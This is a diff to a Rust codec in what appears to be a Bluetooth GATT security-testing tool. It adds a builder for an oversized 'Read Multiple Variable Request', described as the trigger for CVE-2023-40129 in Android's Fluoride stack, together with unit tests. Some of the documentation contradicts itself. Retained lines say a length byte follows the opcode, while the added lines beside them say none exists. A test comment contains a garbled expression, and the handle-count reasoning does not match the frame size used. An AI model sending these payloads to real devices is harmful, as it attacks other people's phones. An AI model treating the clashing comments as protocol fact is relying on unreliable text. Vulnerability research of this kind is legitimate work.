@@ -14,8 +14,10 @@
 //!     the size of the response buffer the peer allocates. Several Android
 //!     GATT bugs are only reachable with a specific MTU.
 //!   - [`build_read_multiple_variable_request`] builds the
-//!     `Read Multiple Variable Request`, whose length field is the primitive
-//!     behind CVE-2023-40129 (the Fluoride GATT integer underflow).
+//!     `Read Multiple Variable Request`, and
+//!     [`build_read_multiple_variable_overflow_request`] builds the long
+//!     handle-list variant that is the primitive behind CVE-2023-40129 (the
+//!     Fluoride GATT integer underflow).
 //!
 //! Everything here is a pure codec — no I/O — so it is unit-testable.
 
@@ -199,21 +201,69 @@ pub fn build_write_command(handle: u16, value: &[u8]) -> Vec<u8> {
 /// Build a `Read Multiple Variable Request`.
 ///
 /// The length byte that follows the opcode is the number of ATTRIBUTE
-/// HANDLES that follow, not the number of bytes. Several Android GATT
-/// implementations compute the response size from that field without
-/// checking it against the number of handles actually supplied, which is the
-/// integer underflow behind CVE-2023-40129.
+/// The `Read Multiple Variable Request` has **no length or count octet**:
+/// the wire format is `opcode(0x20) | attribute_handle(2, little-endian) |
+/// attribute_handle(2) | ...`, and the receiver derives the handle count as
+/// `pdu_length / 2` (BlueZ `read_multiple_cb` does exactly `length / 2`, and
+/// AOSP's `gatt_process_read_multi_req` pulls handles while two or more bytes
+/// remain).
 ///
-/// `handles` is the list of handles; `declared_len` overrides the length
-/// byte so a tester can send a length that disagrees with the payload —
-/// which is the whole point of the probe.
-pub fn build_read_multiple_variable_request(handles: &[u16], declared_len: Option<u8>) -> Vec<u8> {
-    let len = declared_len.unwrap_or_else(|| u8::try_from(handles.len()).unwrap_or(u8::MAX));
-    let mut out = Vec::with_capacity(2 + handles.len() * 2);
+/// The previous builder inserted a byte between the opcode and the handles and
+/// called it a "declared length". Every request it produced was shifted: for
+/// `[0x0001, 0x0002]` the peer read handles `0x0102` and `0x0200`, and the
+/// `0xFF` used for the destructive variant was merely the low byte of the
+/// handle `0x01FF`. The CVE-2023-40129 primitive was never actually reached.
+///
+/// CVE-2023-40129 itself is an integer underflow in Fluoride's response-size
+/// computation, reached by supplying a **large number of handles** so the
+/// computed size wraps — see [`build_read_multiple_variable_overflow_request`].
+pub fn build_read_multiple_variable_request(handles: &[u16]) -> Vec<u8> {
+    let mut out = Vec::with_capacity(1 + handles.len() * 2);
     out.push(ATT_READ_MULTIPLE_VARIABLE_REQ);
-    out.push(len);
     for h in handles {
         out.extend_from_slice(&h.to_le_bytes());
+    }
+    out
+}
+
+/// The malformed variant of the `Read Multiple Variable Request`.
+///
+/// The underflow behind CVE-2023-40129 is in the *response* size computed from
+/// the number of handles the request references, so the malformation is a long
+/// handle list — not a corrupt length byte (which does not exist). The handle
+/// list is repeated until the request is `target_len` octets.
+///
+/// AOSP computes `p_data->len = (nr_of_handles * (att_hdr_len + 2)) - 1` and
+/// stores it in a `uint16_t`; a request referencing roughly 2^16/4 handles
+/// wraps that arithmetic. Reproducing it faithfully needs an MTU-sized frame,
+/// so this builder takes the target length from the caller and repeats the
+/// ALU pattern to reach it: `[0x0001, 0x0002, ..., 0x0001, 0x0002]`.
+///
+/// A short list (fewer than two handles) is invalid by definition — the
+/// specification requires "a set of 2 or more Attribute Handles" — so the
+/// minimum is padded to two handles.
+pub fn build_read_multiple_variable_overflow_request(
+    handles: &[u16],
+    target_len: usize,
+) -> Vec<u8> {
+    // The handle pattern to repeat. A single repeated handle keeps every
+    // attribute reference well-formed, which is what drives the response-size
+    // arithmetic rather than a malformed-handle error.
+    let pattern: Vec<u16> = if handles.is_empty() {
+        vec![0x0001, 0x0002]
+    } else {
+        handles
+            .iter()
+            .copied()
+            .chain(handles.first().copied().into_iter())
+            .collect()
+    };
+    let mut out = vec![ATT_READ_MULTIPLE_VARIABLE_REQ];
+    let mut cycle = 0usize;
+    while out.len() < target_len {
+        let h = pattern[cycle % pattern.len()];
+        out.extend_from_slice(&h.to_le_bytes());
+        cycle += 1;
     }
     out
 }
@@ -377,18 +427,40 @@ mod tests {
         assert_eq!(err.code_name(), "Invalid Attribute Value Length"); // audit-allow: test
     }
 
+    /// The Read Multiple Variable Request is `opcode | handles` — **no length
+    /// octet**. BlueZ (`read_multiple_cb`) computes the handle count as
+    /// `length / 2`, so a request with a length byte between the opcode and
+    /// the handles is read as two shifted handles.
     #[test]
-    fn read_multiple_variable_length_field_is_controllable() {
-        // The declared length disagrees with the number of handles — the
-        // underflow primitive.
-        let pdu = build_read_multiple_variable_request(&[0x0001, 0x0002], Some(0xFF));
-        assert_eq!(pdu[0], ATT_READ_MULTIPLE_VARIABLE_REQ); // audit-allow: test
-        assert_eq!(pdu[1], 0xFF); // audit-allow: test
-        assert_eq!(pdu.len(), 2 + 4); // audit-allow: test
+    fn read_multiple_variable_request_is_opcode_then_handles() {
+        let pdu = build_read_multiple_variable_request(&[0x0001, 0x0002]);
+        assert_eq!(pdu, vec![0x20, 0x01, 0x00, 0x02, 0x00]); // audit-allow: test
 
-        // Without an override the length matches the handle count.
-        let pdu = build_read_multiple_variable_request(&[0x0001, 0x0002], None);
-        assert_eq!(pdu[1], 2); // audit-allow: test
+        // Little-endian, one handle per two octets.
+        let pdu = build_read_multiple_variable_request(&[0x1234]);
+        assert_eq!(pdu, vec![0x20, 0x34, 0x12]); // audit-allow: test
+    }
+
+    /// The CVE-2023-40129 primitive is a long handle list, not a corrupt
+    /// length field — there is none to corrupt.
+    #[test]
+    fn read_multiple_variable_overflow_request_repeats_handles() {
+        let pdu = build_read_multiple_variable_overflow_request(&[], 517);
+        assert_eq!(pdu[0], ATT_READ_MULTIPLE_VARIABLE_REQ); // audit-allow: test
+        // 517 o/ 2 = 258 handles + opcode.
+        assert_eq!(pdu.len(), 517); // audit-allow: test
+        let handle_count = (pdu.len() - 1) / 2;
+        assert_eq!(handle_count, 258); // audit-allow: test
+        // Every handle is a well-formed 0x0001/0x0002 pair.
+        for i in 0..handle_count {
+            let h = u16::from_le_bytes([pdu[1 + i * 2], pdu[2 + i * 2]]);
+            let expected = if i % 2 == 0 { 0x0001 } else { 0x0002 };
+            assert_eq!(h, expected); // audit-allow: test
+        }
+
+        // Fewer than two handles is padded to two.
+        let pdu = build_read_multiple_variable_overflow_request(&[0x0040], 23);
+        assert_eq!(pdu.len(), 23); // audit-allow: test
     }
 
     #[test]
